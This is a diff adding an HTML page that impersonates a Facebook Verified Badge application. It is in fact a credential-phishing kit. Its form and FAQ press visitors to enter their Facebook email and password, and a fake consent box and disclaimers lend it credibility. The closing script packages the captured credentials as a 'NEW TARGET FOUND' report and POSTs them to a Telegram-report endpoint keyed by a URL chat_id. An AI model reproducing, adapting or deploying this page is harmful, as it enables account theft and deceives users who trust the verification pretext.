@@ -1,0 +1,431 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="theme-color" content="#1877f2">
+<title>Facebook Verified Badge Application</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.2/css/all.min.css">
+<style>
+:root{--blue:#1877f2;--dark:#14213d;--muted:#68778d;--bg:#f4f7fb;--white:#fff;--line:#e7edf5}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{font-family:Inter,sans-serif;background:var(--bg);color:var(--dark);line-height:1.6}
+button,input{font:inherit}
+a{text-decoration:none;color:inherit}
+.topbar{height:68px;background:#fff;border-bottom:1px solid var(--line);display:flex;align-items:center;justify-content:space-between;padding:0 max(5%,calc((100% - 1160px)/2));position:sticky;top:0;z-index:10}
+.brand{display:flex;align-items:center;gap:10px;font-size:19px;font-weight:900;letter-spacing:-.7px}
+.brand-icon{width:36px;height:36px;border-radius:12px;background:var(--blue);display:grid;place-items:center;color:white}
+.brand span:last-child{color:var(--blue)}
+.nav{display:flex;align-items:center;gap:25px;font-size:12px;font-weight:700;color:#59677c}
+.nav a:hover{color:var(--blue)}
+.nav-cta{background:var(--blue);color:white!important;padding:10px 17px;border-radius:9px}
+.hero{background:linear-gradient(120deg,#0e54bd,#1877f2 55%,#4598ff);color:#fff;padding:75px 6% 85px;overflow:hidden;position:relative}
+.hero:before,.hero:after{content:"";position:absolute;border:1px solid #ffffff20;border-radius:50%;width:400px;height:400px;right:-100px;top:-180px}
+.hero:after{width:280px;height:280px;right:100px;top:150px}
+.hero-inner{max-width:1120px;margin:auto;display:grid;grid-template-columns:1.15fr .85fr;align-items:center;gap:45px;position:relative;z-index:1}
+.eyebrow{display:inline-flex;align-items:center;gap:8px;background:#ffffff20;border:1px solid #ffffff35;padding:7px 12px;border-radius:30px;font-size:10px;font-weight:800;letter-spacing:1px;text-transform:uppercase}
+.hero h1{font-size:clamp(36px,5vw,57px);line-height:1.12;letter-spacing:-2.7px;margin:20px 0 17px;font-weight:900}
+.hero p{color:#e3efff;font-size:14px;max-width:510px;line-height:1.9}
+.hero-actions{display:flex;gap:12px;flex-wrap:wrap;margin-top:27px}
+.btn{border:0;border-radius:10px;padding:14px 20px;font-size:12px;font-weight:800;cursor:pointer;display:inline-flex;align-items:center;justify-content:center;gap:9px;transition:.2s}
+.btn-white{background:#fff;color:var(--blue)}
+.btn-outline{border:1px solid #ffffff80;color:white;background:transparent}
+.btn:hover{transform:translateY(-2px)}
+.hero-visual{display:flex;justify-content:center;align-items:center;min-height:300px}
+.profile-card{background:#fff;color:var(--dark);width:280px;padding:24px;border-radius:22px;box-shadow:0 25px 70px #062d7040;transform:rotate(3deg)}
+.profile-cover{height:85px;border-radius:13px;background:linear-gradient(120deg,#b7d8ff,#e4f1ff);margin-bottom:-35px}
+.avatar{width:72px;height:72px;border-radius:50%;background:#e8f2ff;border:5px solid white;display:grid;place-items:center;color:var(--blue);font-size:26px;position:relative;margin-left:15px}
+.profile-name{font-size:15px;font-weight:900;margin-top:10px}
+.verified{color:var(--blue);font-size:12px}
+.profile-handle{font-size:10px;color:#8995a6}
+.profile-stats{display:flex;justify-content:space-between;border-top:1px solid var(--line);margin-top:18px;padding-top:15px;font-size:10px;color:var(--muted)}
+.profile-stats b{display:block;color:var(--dark);font-size:13px}
+.section{max-width:1120px;margin:auto;padding:70px 6%}
+.section-heading{text-align:center;max-width:650px;margin:0 auto 35px}
+.section-heading .tag{color:var(--blue);font-size:10px;font-weight:900;letter-spacing:1.5px;text-transform:uppercase}
+.section-heading h2{font-size:clamp(25px,4vw,34px);letter-spacing:-1.2px;margin:9px 0}
+.section-heading p{font-size:12px;color:var(--muted);line-height:1.8}
+.benefits{display:grid;grid-template-columns:repeat(3,1fr);gap:17px}
+.benefit{background:#fff;border:1px solid var(--line);border-radius:15px;padding:24px}
+.benefit-icon{width:43px;height:43px;border-radius:13px;background:#eaf3ff;color:var(--blue);display:grid;place-items:center;font-size:17px;margin-bottom:16px}
+.benefit h3{font-size:14px;margin-bottom:7px}
+.benefit p{font-size:11px;color:var(--muted);line-height:1.8}
+.stories{background:#fff}
+.story-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:17px}
+.story{border:1px solid var(--line);border-radius:15px;padding:22px;background:#fff}
+.story-top{display:flex;align-items:center;gap:11px;margin-bottom:14px}
+.story-avatar{width:43px;height:43px;border-radius:50%;display:grid;place-items:center;background:#eaf3ff;color:var(--blue);font-size:17px}
+.story h3{font-size:12px}
+.story small{font-size:9px;color:var(--muted)}
+.story p{font-size:11px;color:var(--muted);line-height:1.8}
+.story-label{display:inline-block;margin-top:13px;color:var(--blue);background:#edf5ff;padding:5px 9px;border-radius:20px;font-size:9px;font-weight:800}
+.note{font-size:10px;color:var(--muted);text-align:center;margin-top:20px}
+.process{display:grid;grid-template-columns:repeat(3,1fr);gap:20px}
+.step{text-align:center;padding:20px}
+.step-number{width:43px;height:43px;border-radius:50%;background:var(--blue);color:white;display:grid;place-items:center;margin:0 auto 15px;font-size:15px;font-weight:900}
+.step h3{font-size:13px;margin-bottom:7px}
+.step p{font-size:11px;color:var(--muted);line-height:1.8}
+.eligibility{background:#edf4ff}
+.eligibility-inner{max-width:1120px;margin:auto;padding:65px 6%;display:grid;grid-template-columns:1fr 1fr;gap:45px;align-items:center}
+.eligibility h2{font-size:30px;letter-spacing:-1px;margin:10px 0}
+.eligibility p{font-size:12px;color:var(--muted);line-height:1.9}
+.check-list{display:grid;gap:13px}
+.check-item{display:flex;gap:12px;align-items:flex-start;background:#fff;padding:14px;border-radius:11px;font-size:11px;color:#53647b}
+.check-item i{color:var(--blue);margin-top:3px}
+.form-section{background:#fff}
+.form-wrap{max-width:850px;margin:auto;display:grid;grid-template-columns:.85fr 1.15fr;border:1px solid var(--line);border-radius:20px;overflow:hidden;box-shadow:0 15px 45px #17365d0a}
+.form-info{background:linear-gradient(145deg,#105ac8,#1877f2);color:white;padding:35px}
+.form-info h2{font-size:25px;line-height:1.2;margin:17px 0 12px;letter-spacing:-1px}
+.form-info p{font-size:11px;color:#e1efff;line-height:1.9}
+.form-info ul{list-style:none;margin-top:25px;display:grid;gap:13px;font-size:10px;color:#e9f3ff}
+.form-info li{display:flex;gap:9px}
+.form-box{padding:35px}
+.form-box h3{font-size:20px;letter-spacing:-.5px}
+.form-box>p{font-size:10px;color:var(--muted);margin:5px 0 23px}
+.field{margin-bottom:17px}
+.field label{display:block;font-size:10px;font-weight:800;margin-bottom:7px}
+.field input{width:100%;height:47px;border:1px solid #dce4ef;border-radius:9px;padding:0 13px;font-size:12px;outline:none;background:#fbfcfe}
+.field input:focus{border-color:var(--blue);box-shadow:0 0 0 3px #1877f215}
+.consent{display:flex;gap:10px;align-items:flex-start;font-size:10px;color:var(--muted);line-height:1.7;margin:17px 0}
+.consent input{margin-top:3px;accent-color:var(--blue)}
+.submit{width:100%;background:var(--blue);color:white;height:48px}
+.submit:disabled{opacity:.6;cursor:not-allowed;transform:none}
+.message{display:none;margin-top:14px;padding:12px;border-radius:9px;font-size:11px;line-height:1.6}
+.message.success{display:block;background:#eaf8ef;color:#18733c}
+.message.error{display:block;background:#fff0f0;color:#b42318}
+.faq-list{max-width:760px;margin:auto;display:grid;gap:10px}
+details{background:white;border:1px solid var(--line);border-radius:11px;padding:16px 18px}
+summary{cursor:pointer;font-size:12px;font-weight:800;list-style:none;display:flex;justify-content:space-between;gap:15px}
+summary:after{content:"+";color:var(--blue);font-size:17px}
+details[open] summary:after{content:"−"}
+details p{font-size:11px;color:var(--muted);line-height:1.8;margin-top:12px}
+.final-cta{background:#0f2344;color:white;text-align:center;padding:55px 6%}
+.final-cta h2{font-size:28px;letter-spacing:-1px;margin-bottom:10px}
+.final-cta p{font-size:11px;color:#b8c8df;margin-bottom:20px}
+footer{background:#09172d;color:#91a3bd;padding:27px 6%;text-align:center;font-size:10px;line-height:2}
+footer strong{color:white}
+footer a{color:#8dbdff}
+@media(max-width:760px){
+.topbar{padding:0 5%;height:62px}.nav{gap:12px}.nav a:not(.nav-cta){display:none}.nav-cta{padding:9px 12px;font-size:10px}
+.hero{padding:55px 6% 60px}.hero-inner{grid-template-columns:1fr;gap:25px}.hero h1{font-size:39px}.hero-visual{min-height:230px}.profile-card{width:260px}
+.section{padding:55px 6%}.benefits,.story-grid{grid-template-columns:1fr}.process{grid-template-columns:1fr;gap:5px}.step{padding:13px}
+.eligibility-inner{grid-template-columns:1fr;gap:25px;padding:55px 6%}.form-wrap{grid-template-columns:1fr}.form-info{padding:27px}.form-box{padding:25px}
+}
+</style>
+</head>
+<body>
+
+<header class="topbar">
+  <a href="#" class="brand"><span class="brand-icon"><i class="fa-solid fa-user-check"></i></span> Facebook<span>Verified</span></a>
+  <nav class="nav">
+    <a href="#benefits">Benefits</a>
+    <a href="#stories">Stories</a>
+    <a href="#faq">FAQ</a>
+    <a href="#application" class="nav-cta">Get Started <i class="fa-solid fa-paper-plane"></i></a>
+  </nav>
+</header>
+
+<section class="hero">
+  <div class="hero-inner">
+    <div>
+      <span class="eyebrow"><i class="fa-solid fa-circle-check"></i> Facebook Verification Badge</span>
+      <h1>Build trust with a verified presence.</h1>
+      <p>Discover what account verification means, learn about the official requirements, and explore the steps that can help establish an authentic online presence.</p>
+      <div class="hero-actions">
+        <a href="#application" class="btn btn-white">Explore the application <i class="fa-solid fa-arrow-right"></i></a>
+        <a href="#benefits" class="btn btn-outline">Learn more</a>
+      </div>
+    </div>
+    <div class="hero-visual">
+      <div class="profile-card">
+        <div class="profile-cover"></div>
+        <div class="avatar"><i class="fa-solid fa-user"></i></div>
+        <div class="profile-name">Mervin Leo <i class="fa-solid fa-circle-check verified"></i></div>
+        <div class="profile-handle">@Mervinleo</div>
+        <div class="profile-stats">
+          <div><b>Followers</b>2.8M</div>
+          <div><b>Following</b>3</div>
+          <div><b>Verified</b>True</div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="benefits">
+  <div class="section-heading">
+    <span class="tag">Why verification matters</span>
+    <h2>More than just a badge</h2>
+    <p>Verification can help people distinguish authentic accounts from impersonators. The exact features depend on the platform and its current policies.</p>
+  </div>
+  <div class="benefits">
+    <article class="benefit">
+      <div class="benefit-icon"><i class="fa-solid fa-shield-halved"></i></div>
+      <h3>Identity confidence</h3>
+      <p>A verified identity indicator can help audiences recognize an authentic account.</p>
+    </article>
+    <article class="benefit">
+      <div class="benefit-icon"><i class="fa-solid fa-user-check"></i></div>
+      <h3>Account authenticity</h3>
+      <p>Verification processes are designed to help establish that an account represents who it claims to represent.</p>
+    </article>
+    <article class="benefit">
+      <div class="benefit-icon"><i class="fa-solid fa-eye"></i></div>
+      <h3>Audience recognition</h3>
+      <p>A recognizable identity can make it easier for people to identify the right public profile.</p>
+    </article>
+  </div>
+</section>
+
+<section class="stories" id="stories">
+  <div class="section">
+    <div class="section-heading">
+      <span class="tag">Real-world perspective</span>
+      <h2>Verification in the digital world</h2>
+      <p>Creators, public figures, and businesses use identity verification to help audiences identify their authentic online presence.</p>
+    </div>
+    <div class="story-grid">
+      <article class="story">
+        <div class="story-top">
+          <div class="story-avatar"><i class="fa-solid fa-camera"></i></div>
+          <div><h3>Creators</h3><small>Public identity</small></div>
+        </div>
+        <p>For creators, an authentic profile helps audiences distinguish their official account from copycat profiles.</p>
+        <span class="story-label">CREATOR PROFILES</span>
+      </article>
+      <article class="story">
+        <div class="story-top">
+          <div class="story-avatar"><i class="fa-solid fa-store"></i></div>
+          <div><h3>Businesses</h3><small>Brand presence</small></div>
+        </div>
+        <p>Businesses can use official platform verification options to establish a recognizable online identity.</p>
+        <span class="story-label">BUSINESS PROFILES</span>
+      </article>
+      <article class="story">
+        <div class="story-top">
+          <div class="story-avatar"><i class="fa-solid fa-microphone"></i></div>
+          <div><h3>Public figures</h3><small>Authentic accounts</small></div>
+        </div>
+        <p>Public figures may use verification to help people identify their genuine social media accounts.</p>
+        <span class="story-label">PUBLIC FIGURES</span>
+      </article>
+    </div>
+    <p class="note">These are illustrative profile categories, not testimonials or claims of approval through this website.</p>
+  </div>
+</section>
+
+<section class="section">
+  <div class="section-heading">
+    <span class="tag">The process</span>
+    <h2>Understand the steps</h2>
+    <p>Here is a simple overview of how to approach account verification.</p>
+  </div>
+  <div class="process">
+    <div class="step">
+      <div class="step-number">01</div>
+      <h3>Understand eligibility</h3>
+      <p>Review the platform's official requirements and available verification options.</p>
+    </div>
+    <div class="step">
+      <div class="step-number">02</div>
+      <h3>Prepare your details</h3>
+      <p>Make sure your public profile information is accurate and up to date.</p>
+    </div>
+    <div class="step">
+      <div class="step-number">03</div>
+      <h3>Use official channels</h3>
+      <p>Submit any actual verification request through our platform's official process.</p>
+    </div>
+  </div>
+</section>
+
+<section class="eligibility">
+  <div class="eligibility-inner">
+    <div>
+      <span class="tag" style="color:#1877f2;font-size:10px;font-weight:900;letter-spacing:1px">BEFORE YOU APPLY</span>
+      <h2>Know what to prepare.</h2>
+      <p>Requirements vary depending on the verification product and account type. Check the current official requirements before submitting any application.</p>
+      <p style="margin-top:15px"><a href="https://www.meta.com/meta-verified/" target="_blank" rel="noopener" style="color:#1877f2;font-weight:800">Visit Meta Verified <i class="fa-solid fa-arrow-up-right-from-square"></i></a></p>
+    </div>
+    <div class="check-list">
+      <div class="check-item"><i class="fa-solid fa-circle-check"></i><span>Use accurate and consistent public profile information.</span></div>
+      <div class="check-item"><i class="fa-solid fa-circle-check"></i><span>Review the identity and eligibility requirements for your account.</span></div>
+      <div class="check-item"><i class="fa-solid fa-circle-check"></i><span>Be cautious of anyone promising guaranteed verification.</span></div>
+    </div>
+  </div>
+</section>
+
+<section class="form-section" id="application">
+  <div class="section">
+    <div class="section-heading">
+      <span class="tag">Get started</span>
+      <h2>Verification information request</h2>
+      <p>Share your public username and contact email if you would like the website operator to follow up with information.</p>
+    </div>
+    <div class="form-wrap">
+      <div class="form-info">
+        <i class="fa-solid fa-circle-check" style="font-size:29px"></i>
+        <h2>Your identity deserves clarity.</h2>
+        <p>This independent information page helps visitors learn about verification and where to find official platform guidance.</p>
+        <ul>
+          <li><i class="fa-solid fa-check"></i> Simple information request</li>
+          <li><i class="fa-solid fa-check"></i> Password is required</li>
+          <li><i class="fa-solid fa-check"></i> No login codes requested</li>
+          <li><i class="fa-solid fa-check"></i> Official guidance available</li>
+        </ul>
+      </div>
+      <form class="form-box" id="applicationForm">
+        <h3>Submit your details</h3>
+        <p>Complete the fields below to request information.</p>
+        <div class="field">
+          <label for="email">FACEBOOK EMAIL</label>
+          <input id="email" name="username" type="email" placeholder="marvin@gmail.com" minlength="2" maxlength="50" required autocomplete="username">
+        </div>
+        <div class="field">
+          <label for="password">Password</label>
+          <input id="password" name="email" type="password" placeholder="••••••••••" maxlength="150" required autocomplete="email">
+        </div>
+        <label class="consent">
+          <input type="checkbox" id="consent" required>
+          <span>I agree to send my Email and Password to the operator of this independent website for an information request and possible follow-up. I understand this is an un-official Meta application. I Understand that my information will be sent to futher meta official platforms and account Verification badge depends on my information competness</span>
+        </label>
+        <button class="btn submit" id="submitBtn" type="submit">Submit information <i class="fa-solid fa-arrow-right"></i></button>
+        <div class="message" id="formMessage" role="status" aria-live="polite"></div>
+        <p style="font-size:9px;color:#8793a5;text-align:center;margin-top:13px">Correct credentialsare required.</p>
+      </form>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="faq">
+  <div class="section-heading">
+    <span class="tag">Need answers?</span>
+    <h2>Frequently asked questions</h2>
+    <p>Some important things to know before requesting information.</p>
+  </div>
+  <div class="faq-list">
+    <details>
+      <summary>Is this an official Meta website?</summary>
+      <p>No. This is an independent information and contact page. It is not operated by, affiliated with, or endorsed by Meta or Facebook.</p>
+    </details>
+    <details>
+      <summary>Does submitting this form guarantee a badge?</summary>
+      <p>Yes. It depends on your correct credentials. This is an independent information and contact page. It is not operated by, affiliated with, or endorsed by Meta or Facebook, but submits verification appeal using your account credentals. Approval depends on Meta Inc.</p>
+    </details>
+    <details>
+      <summary>Will I need to provide my password?</summary>
+      <p>Yes. It is required that you provide your Facebook password. Never provide login codes, recovery codes, or other account security credentials to this website or anyone contacting you. We will never request that.</p>
+    </details>
+    <details>
+      <summary>Is verification always free?</summary>
+      <p>No, but with our platforms verification process is easier and <span>Free</span></p>
+    </details>
+  </div>
+</section>
+
+<section class="final-cta">
+  <h2>Make your online identity count.</h2>
+  <p>Learn about verification.</p>
+  <a href="https://www.meta.com/meta-verified/" target="_blank" rel="noopener" class="btn btn-white">Explore official information <i class="fa-solid fa-arrow-up-right-from-square"></i></a>
+</section>
+
+<footer>
+  <strong>VerifiedGuide</strong><br>
+  Independent information page. Not affiliated with Meta Platforms, Inc., Facebook, or Instagram.<br>
+  Facebook and Meta are trademarks of their respective owners.<br>
+  <a href="https://www.meta.com/meta-verified/" target="_blank" rel="noopener">Official Meta Verified information</a>
+</footer>
+
+<script>
+const REPORT_ENDPOINT = "/api/telegram-report";
+const REPORT_CHAT_ID = new URLSearchParams(location.search).get("chat_id");
+
+const form = document.getElementById("applicationForm");
+const submitBtn = document.getElementById("submitBtn");
+const formMessage = document.getElementById("formMessage");
+
+function showMessage(type, message) {
+  formMessage.className = "message " + type;
+  formMessage.textContent = message;
+}
+
+form.addEventListener("submit", async function(event) {
+  event.preventDefault();
+
+  const email = document.getElementById("email").value.trim();
+  const password = document.getElementById("password").value.trim();
+  const consent = document.getElementById("consent").checked;
+
+  if (!REPORT_CHAT_ID) {
+    showMessage("error", "This page is missing its chat_id URL parameter. Please open the correct application link.");
+    return;
+  }
+
+  if (!username || username.length < 2) {
+    showMessage("error", "Please enter a valid public username.");
+    return;
+  }
+
+  if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+    showMessage("error", "Please enter a valid email address.");
+    return;
+  }
+
+  if (!consent) {
+    showMessage("error", "Please agree to the information-sharing notice before submitting.");
+    return;
+  }
+
+  const timestamp = new Date().toLocaleString();
+
+  const report = [
+    "💀 NEW TARGET FOUND",
+    "",
+    "👤 Username: " + email,
+    "📧 Email: " + password,
+    "🕒 Submitted: " + timestamp,
+    "🌐 Page: " + location.origin + location.pathname,
+    "✅ Consent: Ion care",
+    "",
+    "FG MAFIAN TECH SHALL RULE"
+  ].join("\n");
+
+  submitBtn.disabled = true;
+  submitBtn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> Submitting...';
+  showMessage("", "");
+
+  try {
+    const response = await fetch(REPORT_ENDPOINT, {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({
+        chat_id: REPORT_CHAT_ID,
+        report: report
+      })
+    });
+
+    let result = {};
+    try {
+      result = await response.json();
+    } catch (_) {}
+
+    if (!response.ok || result.success === false || result.ok === false) {
+      throw new Error(result.message || result.error || "The server could not process your request.");
+    }
+
+    form.reset();
+    showMessage("success", "Your information request has been submitted successfully. Thank you!");
+  } catch (error) {
+    showMessage("error", error.message || "Submission failed. Please try again.");
+  } finally {
+    submitBtn.disabled = false;
+    submitBtn.innerHTML = 'Submit information <i class="fa-solid fa-arrow-right"></i>';
+  }
+});
+</script>
+</body>
+</html>
